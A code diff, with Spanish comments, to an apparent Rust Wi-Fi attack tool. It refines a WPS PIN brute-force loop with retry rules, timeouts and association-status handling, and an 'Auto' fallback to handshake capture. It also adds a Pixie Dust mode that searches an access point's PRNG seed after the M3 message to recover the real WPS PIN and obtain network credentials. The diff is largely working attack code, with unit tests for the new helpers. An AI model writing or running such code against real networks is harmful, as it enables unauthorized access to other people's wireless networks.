@@ -1673,10 +1673,13 @@ struct InconclusiveRetryResult {
 }
 
 /// Reintenta el MISMO PIN ante Inconclusive (M2D del registrador, timeout de
-/// M1/M2/M3, transporte): no los trata como PIN incorrecto. Pueden ser
-/// transitorios (registrador no listo, ventana EAP); tras max_retries
-/// reintentos sigue Inconclusive y el bucle aborta con el motivo anotado. Si
-/// un reintento da otro desenlace (credencial/PIN/bloqueo), se devuelve ese.
+/// M1/M2/M3, transporte): no los trata como PIN incorrecto. El predicado
+/// `should_retry` decide si el intento merece reintento: solo se repite cuando
+/// el AP participó (M2/M4/M6/M8); M2D (registrador sin sesión) y la ausencia
+/// de respuesta EAP se abortan a la primera para que Auto caiga al handshake.
+/// Tras max_retries reintentos sigue Inconclusive y el bucle aborta con el
+/// motivo anotado. Si un reintento da otro desenlace (credencial/PIN/bloqueo),
+/// se devuelve ese.
 fn retry_inconclusive<F, P>(attempt: &mut F, max_retries: u32, mut should_retry: P) -> InconclusiveRetryResult
 where
     F: FnMut(u32) -> (WpsAttemptReport, PinAttemptOutcome),
@@ -1700,6 +1703,46 @@ where
         }
     }
     InconclusiveRetryResult { rep, outcome, retries }
+}
+
+/// Registra el estado de asociación sin degradar un `Some(0)` ya confirmado.
+/// Un refresco de AssocReq mientras se espera EAP recibe status 17 ("ya
+/// asociado") y no debe convertir una asociación correcta en fallida.
+fn keep_assoc_status(slot: &mut Option<u16>, seen: Option<u16>) {
+    if *slot == Some(0) {
+        return;
+    }
+    if let Some(s) = seen {
+        *slot = Some(s);
+    }
+}
+
+/// Ventana para que el AP muestre la primera evidencia EAP (Identity/WSC_Start/
+/// M2/M2D/EAP-fail) desde el EAPOL-Start del intento. Si no aparece, el AP no
+/// está enrolando: el intento termina sin agotar `stepTimeoutMs` y, en Auto,
+/// se cae al handshake en segundos. Config `wps.responseTimeoutMs`
+/// (env `AIC_WPS_RESPONSE_TIMEOUT_MS`); nunca excede el timeout del paso.
+fn wps_response_timeout(step_timeout: Duration, env_ms: Option<u64>) -> Duration {
+    let step_ms = step_timeout.as_millis().max(1) as u64;
+    let lo = 1000.min(step_ms);
+    let ms = env_ms.unwrap_or(6000).clamp(lo, step_ms);
+    Duration::from_millis(ms)
+}
+
+fn wps_response_timeout_now(step_timeout: Duration) -> Duration {
+    let env_ms = std::env::var("AIC_WPS_RESPONSE_TIMEOUT_MS")
+        .ok()
+        .and_then(|v| v.trim().parse::<u64>().ok());
+    wps_response_timeout(step_timeout, env_ms)
+}
+
+/// Solo se reintenta el mismo PIN si el AP llegó a participar en el
+/// intercambio WPS (M2/M4/M6/M8 reales): un stall tras progreso puede ser
+/// transitorio. M2D (registrador sin sesión activa), la ausencia de respuesta
+/// EAP y un stall antes de M2 no se reintentan: no son fallo del PIN y en Auto
+/// solo quemarían el timeout.
+fn wps_should_retry_inconclusive(rep: &WpsAttemptReport) -> bool {
+    rep.m2 || rep.m4 || rep.m6 || rep.m8
 }
 
 fn wps_mask(pin: &[u8]) -> String {
@@ -1756,7 +1799,9 @@ fn wps_pin_attempt(
     // reenvía mientras no haya respuesta EAP (sin Identity/Start/M1).
     let mut last_estart_resend = Instant::now();
     let mut last_assoc_refresh = Instant::now();
+    let mut last_assoc_resp_log: Option<u16> = None;
     let mut identity_eid: u8 = 0;
+    let mut identity_at: Option<Instant> = None;
     let mut start_eid: u8 = 0;
     let mut start_received = false;
     let mut m1_id_used: u8 = 0;
@@ -1781,10 +1826,27 @@ fn wps_pin_attempt(
         uuid_e.copy_from_slice(&hasher.finalize()[..16]);
     }
     let mut wps_session = EnrolleeSession::new(sta, uuid_e, nonce_e, link.privk.clone());
+    // 1.0.140: el registrador cierra la sesion con M2D; el intento termina
+    // alli (sin bucle de espera de boton) y Auto cae al handshake.
+    let response_timeout = wps_response_timeout_now(timeout);
     let deadline = Instant::now() + timeout;
+    let mut ap_eap_seen = false;
     while Instant::now() < deadline {
         if wps_cancel_requested() {
             rep.cancelled = true;
+            break;
+        }
+        // Gate de respuesta: si el AP no inicia EAP en la ventana corta, no
+        // esta enrolando. Devolver inconcluso con token propio (sin retry).
+        if !ap_eap_seen && estart_at.elapsed() >= response_timeout {
+            rep.inconclusive = Some(format!(
+                "sin_respuesta_eap: el AP no inicio EAP (sin Identity/WSC_Start/M2/M2D) en {} ms",
+                response_timeout.as_millis()
+            ));
+            println!(
+                "AIC_WPS_PROBE sin_respuesta_eap tras {} ms (AP sin respuesta al inicio WPS)",
+                response_timeout.as_millis()
+            );
             break;
         }
         // 1.0.134: mientras el AP no inicie EAP (sin Identity ni WSC_Start)
@@ -1799,7 +1861,11 @@ fn wps_pin_attempt(
         }
         // M1 solo tras EAP-Request Expanded WSC_Start (hostap: WAIT_START).
         // En modo stale (sin Start) se mantiene el fallback diagnostico a 4 s.
-        if !rep.m1 && (start_received || (link.stale && estart_at.elapsed() > Duration::from_secs(4))) {
+        // 1.0.140: algunos APs con PBC activo no mandan Start y esperan M1 tras
+        // la Identity; se envia M1 a los 2 s sin Start (id de la Identity).
+        if !rep.m1 && (start_received
+            || (link.stale && estart_at.elapsed() > Duration::from_secs(4))
+            || identity_at.map(|t| t.elapsed() > Duration::from_secs(2)).unwrap_or(false)) {
             let m1 = if link.pbc { wps_session.build_m1_pbc() } else { wps_session.build_m1() };
             m1_bytes = m1.clone();
             m1_id_used = if start_received { start_eid } else if rep.identity { identity_eid } else { eap_counter };
@@ -1874,8 +1940,16 @@ fn wps_pin_attempt(
             let st = (rf.fc >> 4) & 0xf;
             if ft == 0 && st == 1 && rf.a1 == sta && f.len() >= 28 {
                 let status = u16::from_le_bytes([f[26], f[27]]);
-                rep.assoc_status = Some(status);
-                println!("AIC_WPS_PROBE assoc_resp status={status}");
+                // El refresco de AssocReq (cada 3 s esperando EAP) recibe
+                // AssocResp 17 ("ya asociado"); nunca debe degradar un
+                // Some(0) ya confirmado (medido 08:47:38, cont.254).
+                if rep.assoc_status != Some(0) {
+                    keep_assoc_status(&mut rep.assoc_status, Some(status));
+                }
+                if last_assoc_resp_log != Some(status) {
+                    last_assoc_resp_log = Some(status);
+                    println!("AIC_WPS_PROBE assoc_resp status={status}");
+                }
                 continue;
             }
             if ft != 2 {
@@ -1897,6 +1971,7 @@ fn wps_pin_attempt(
             if rf.a2 != bssid {
                 continue;
             }
+            ap_eap_seen = true;
             println!("AIC_WPS_PROBE_FRAME code={code} id={eid} type=0x{etype:02x} len={}", f.len());
             if code == 4 {
                 rep.eap_fail = true;
@@ -1923,6 +1998,7 @@ fn wps_pin_attempt(
             if code == 1 && etype == 1 {
                 rep.identity = true;
                 identity_eid = eid;
+                identity_at = Some(Instant::now());
                 // hostap EAP-WSC: la identidad del enrollee es el literal
                 // WFA-SimpleConfig-Enrollee-1-0 (no la MAC); el servidor elige
                 // rol enrollee por este string.
@@ -2077,6 +2153,10 @@ fn wps_pin_attempt(
                             return rep;
                         }
                         rep.m2d = true;
+                        rep.inconclusive = Some(format!(
+                            "M2D del AP (cfg_error={}): registrador WPS sin sesion activa; WSC_ACK enviado; sin M2 (se detiene sin reintentar)",
+                            info.config_error
+                        ));
                         let ack = wps_build_wsc_ack(&info.enrollee_nonce, &info.registrar_nonce);
                         let eap_ack = build_eap_wfa(2, eid, 0x02, &ack);
                         let frame_ack = build_aic_eap_frame(bssid, sta, &eap_ack);
@@ -2085,6 +2165,11 @@ fn wps_pin_attempt(
                             "AIC_WPS_PROBE m2d cfg_error={} enrollee_nonce_ok=true wsc_ack_sent len={} tx={}",
                             info.config_error, ack.len(), tx_ack
                         );
+                        // M2D = registrador sin Device Password/sesión activa
+                        // (hostap: WSC_ACK y esperar M2). No hay M2 que esperar
+                        // en Auto: se devuelve el intento ya para no gastar
+                        // timeout ni reintentos.
+                        return rep;
                     }
                     Err(e) => {
                         rep.inconclusive = Some(format!("M2D invalido: {e}"));
@@ -2092,7 +2177,6 @@ fn wps_pin_attempt(
                         return rep;
                     }
                 }
-                continue;
             }
             if mtype == MSG_M2 {
                 rep.m2 = true;
@@ -2353,6 +2437,27 @@ fn wps_registrar_attempt(
         rep.cancelled = true;
         return rep;
     }
+    // Pixie por semilla (Fase 1/2): si el llamador habilita `AIC_WPS_PIXIE_SEEDS`,
+    // tras M3 se busca la semilla del PRNG del AP y se recupera el PIN real,
+    // que sustituye al placeholder para que M4/M6 sean válidos.
+    let pixie_seed_count: u64 = std::env::var("AIC_WPS_PIXIE_SEEDS")
+        .ok()
+        .and_then(|v| v.trim().parse().ok())
+        .unwrap_or(0);
+    let pixie_model = match std::env::var("AIC_WPS_PIXIE_MODEL").ok().as_deref() {
+        Some("mt") | Some("mt19937") => PixiePrng::Mt19937,
+        _ => PixiePrng::Sha256Ctr,
+    };
+    let pixie_seed_start: u64 = std::env::var("AIC_WPS_PIXIE_SEED_START")
+        .ok()
+        .and_then(|v| v.trim().parse().ok())
+        .unwrap_or_else(|| {
+            std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .map(|d| d.as_secs())
+                .unwrap_or(0)
+                .saturating_sub(3600)
+        });
     let uuid_r = {
         use sha2::{Digest, Sha256};
         let mut hasher = Sha256::new();
@@ -2503,6 +2608,50 @@ fn wps_registrar_attempt(
                     if let Err(e) = session.process_m3(m3_payload.as_deref().unwrap_or(&[]), &m2_payload) {
                         rep.inconclusive = Some(format!("m3: {e}"));
                         return rep;
+                    }
+                    // Pixie por semilla: con M1+M3 se intenta recuperar el PIN
+                    // antes de enviar M4 (así M4/M6 salen correctos a la primera).
+                    // Por trozos para respetar Detener y dar progreso.
+                    if pixie_seed_count > 0 {
+                        let mut start = pixie_seed_start;
+                        let mut left = pixie_seed_count;
+                        let mut hit = None;
+                        // Respeta Detener Y el deadline del intento: la
+                        // búsqueda no debe comerse el intercambio WPS.
+                        while left > 0 && !wps_cancel_requested() && Instant::now() < deadline {
+                            let chunk = left.min(500);
+                            hit = session.pixie_recover_pin_from_seeds(start, chunk, pixie_model);
+                            if hit.is_some() {
+                                break;
+                            }
+                            start = start.saturating_add(chunk);
+                            left -= chunk;
+                            println!("AIC_WPS_REG pixie_progress desde={start} quedan={left}");
+                        }
+                        if wps_cancel_requested() {
+                            rep.cancelled = true;
+                            return rep;
+                        }
+                        if hit.is_none() && left > 0 {
+                            println!("AIC_WPS_REG pixie_budget agotado (deadline) quedan={left}");
+                        }
+                        match hit {
+                            Some(hit) => {
+                                rep.pixie_ok = true;
+                                rep.pin = Some(hit.pin);
+                                session.set_pin(hit.pin);
+                                println!(
+                                    "AIC_WPS_REG pixie_seed={} modelo={:?} pixie_pin={}",
+                                    hit.seed, pixie_model, wps_mask(&hit.pin)
+                                );
+                            }
+                            None => println!(
+                                "AIC_WPS_REG pixie_seeds={} rango={}..{} sin coincidencia",
+                                pixie_seed_count,
+                                pixie_seed_start,
+                                pixie_seed_start.saturating_add(pixie_seed_count)
+                            ),
+                        }
                     }
                     match session.build_m4(m3_payload.as_deref().unwrap_or(&[]), rs1, rs2, &iv4) {
                         Ok(m4) => {
@@ -3865,9 +4014,7 @@ fn main() {
                             std::thread::sleep(Duration::from_millis(delay_ms));
                         }
                         let rep = wps_pin_attempt(&h, &link, pin, timeout);
-                        if let Some(st) = rep.assoc_status {
-                            assoc_status = Some(st);
-                        }
+                        keep_assoc_status(&mut assoc_status, rep.assoc_status);
                         let outcome = rep.outcome();
                         let label = match &outcome {
                             PinAttemptOutcome::FirstHalfRejected(_) => "primera_mitad_rechazada",
@@ -3932,7 +4079,7 @@ fn main() {
                         }
                         (rep, outcome)
                     }, inconclusive_retries, |rep, _outcome| {
-                        rep.identity || rep.m1 || rep.m2 || rep.eap_fail || rep.cfg_error.is_some()
+                        wps_should_retry_inconclusive(rep)
                     });
                     final_rep = Some(r.rep);
                     r.outcome
@@ -3953,9 +4100,7 @@ fn main() {
             }
             let pin = single_pin.unwrap();
             let rep = wps_pin_attempt(&h, &link, &pin, timeout);
-            if let Some(st) = rep.assoc_status {
-                assoc_status = Some(st);
-            }
+            keep_assoc_status(&mut assoc_status, rep.assoc_status);
             single_rep = Some(rep);
             loop_stop = None;
         }
@@ -3970,9 +4115,7 @@ fn main() {
             for r in 0..2u64 {
                 println!("AIC_WPS_PIN_RETRY pin={} attempt={}", wps_mask(&pin), confirmed_attempts + r + 1);
                 let rep2 = wps_pin_attempt(&h, &link, &pin, timeout);
-                if let Some(st) = rep2.assoc_status {
-                    assoc_status = Some(st);
-                }
+                keep_assoc_status(&mut assoc_status, rep2.assoc_status);
                 if let Some(c) = rep2.cred.clone() {
                     final_rep = Some(rep2);
                     loop_stop = Some(PinLoopStop::Credential { attempts: confirmed_attempts + r + 1, credential: c });
@@ -4066,7 +4209,7 @@ fn main() {
     if md == "aic_wps_registrar" {
         let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
         let Some(bssid) = bssid else {
-            println!("usage: aic_fw.exe aic_wps_registrar <BSSID> <freq> <ssid_hex> <pin8> [step_timeout_ms]");
+            println!("usage: aic_fw.exe aic_wps_registrar <BSSID> <freq> <ssid_hex> <pin8|pixie> [step_timeout_ms]");
             return;
         };
         let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(2412);
@@ -4076,7 +4219,13 @@ fn main() {
             .collect();
         let pin_raw = std::env::args().nth(5).unwrap_or_else(|| "12345670".to_string());
         let step_timeout_ms: u64 = std::env::args().nth(6).and_then(|s| s.parse().ok()).unwrap_or(15000);
-        let pin_digits: Vec<u32> = pin_raw.chars().filter_map(|c| c.to_digit(10)).collect();
+        // `pin=pixie`: PIN desconocido; el placeholder solo sirve para M4 inicial
+        // y la búsqueda por semilla (AIC_WPS_PIXIE_SEEDS) lo sustituye tras M3.
+        let pin_digits: Vec<u32> = if pin_raw.eq_ignore_ascii_case("pixie") {
+            "00000000".chars().filter_map(|c| c.to_digit(10)).collect()
+        } else {
+            pin_raw.chars().filter_map(|c| c.to_digit(10)).collect()
+        };
         if pin_digits.len() != 8 || ssid_bytes.is_empty() || step_timeout_ms < 1000 {
             println!("AIC_WPS_REG_RESULT error=arg_inv pin={} ssid_len={}", pin_raw, ssid_bytes.len());
             return;
@@ -5535,7 +5684,8 @@ fn main() {
 
 #[cfg(test)]
 mod tests {
-    use super::{WpsAttemptReport, PinAttemptOutcome, CFG_DEV_PWD_AUTH_FAILURE, retry_inconclusive, build_wps_assoc_req_ie_full, select_wps_assoc_ie};
+    use super::{WpsAttemptReport, PinAttemptOutcome, CFG_DEV_PWD_AUTH_FAILURE, retry_inconclusive, build_wps_assoc_req_ie_full, select_wps_assoc_ie, keep_assoc_status, wps_response_timeout, wps_should_retry_inconclusive};
+    use std::time::Duration;
     use super::{
         build_msg, build_monitor_params, build_me_config_params, build_me_chan_config_params,
         build_txpwr_lvl_v3_params, build_start_params, build_coex_params,
@@ -6350,5 +6500,60 @@ mod tests {
         let r = retry_inconclusive(&mut attempt, 3, |_, _| true);
         assert_eq!(r.retries, 0);
         assert!(matches!(r.outcome, PinAttemptOutcome::Locked(15)));
+    }
+
+    #[test]
+    fn assoc_status_never_downgrades_confirmed_success() {
+        // Medido 08:47:38: raw_assoc dio Some(0), luego el refresco de
+        // AssocReq recibió status=17 y el resultado final decía
+        // assoc=Some(17) (unassociated). Un Some(0) no se degrada.
+        let mut s = Some(0);
+        keep_assoc_status(&mut s, Some(17));
+        assert_eq!(s, Some(0));
+        // Si aún no hay éxito, un estado posterior sí se registra.
+        let mut f = Some(1);
+        keep_assoc_status(&mut f, Some(17));
+        assert_eq!(f, Some(17));
+        // Y un éxito tardío reemplaza a un estado fallido.
+        keep_assoc_status(&mut f, Some(0));
+        assert_eq!(f, Some(0));
+        // None no borra lo ya registrado.
+        keep_assoc_status(&mut f, None);
+        assert_eq!(f, Some(0));
+    }
+
+    #[test]
+    fn auto_gate_does_not_retry_m2d_or_silent_ap() {
+        // AP que no responde al inicio WPS (sin Identity/M1/M2D): no se reintenta.
+        let silent = WpsAttemptReport::default();
+        assert!(!wps_should_retry_inconclusive(&silent));
+        // Identity aislada sin M2/M2D: tampoco.
+        let ident = WpsAttemptReport { identity: true, ..Default::default() };
+        assert!(!wps_should_retry_inconclusive(&ident));
+        // M2D: registrador sin sesión; se contesta WSC_ACK y se corta sin retry.
+        let m2d = WpsAttemptReport { identity: true, m1: true, m2d: true, ..Default::default() };
+        assert!(!wps_should_retry_inconclusive(&m2d));
+        // Con participación real (M2/M4/M6/M8) sí se puede reintentar el mismo PIN.
+        let m2 = WpsAttemptReport { identity: true, m1: true, m2: true, ..Default::default() };
+        assert!(wps_should_retry_inconclusive(&m2));
+        let m4 = WpsAttemptReport { m2: true, m3: true, m4: true, ..Default::default() };
+        assert!(wps_should_retry_inconclusive(&m4));
+        let m6 = WpsAttemptReport { m4: true, m5: true, m6: true, ..Default::default() };
+        assert!(wps_should_retry_inconclusive(&m6));
+        let m8 = WpsAttemptReport { m6: true, m7: true, m8: true, ..Default::default() };
+        assert!(wps_should_retry_inconclusive(&m8));
+        // El motivo del intento M2D conserva el token y no es éxito EAP.
+        let outcome = m2d.outcome();
+        assert!(matches!(&outcome, PinAttemptOutcome::Inconclusive(r) if r.to_lowercase().contains("m2d")));
+    }
+
+    #[test]
+    fn response_timeout_config_and_clamps() {
+        let step = Duration::from_millis(15000);
+        assert_eq!(wps_response_timeout(step, None), Duration::from_millis(6000));
+        assert_eq!(wps_response_timeout(step, Some(2500)), Duration::from_millis(2500));
+        assert_eq!(wps_response_timeout(step, Some(60_000)), step);
+        assert_eq!(wps_response_timeout(step, Some(10)), Duration::from_millis(1000));
+        assert_eq!(wps_response_timeout(Duration::from_millis(500), Some(6000)), Duration::from_millis(500));
     }
 }
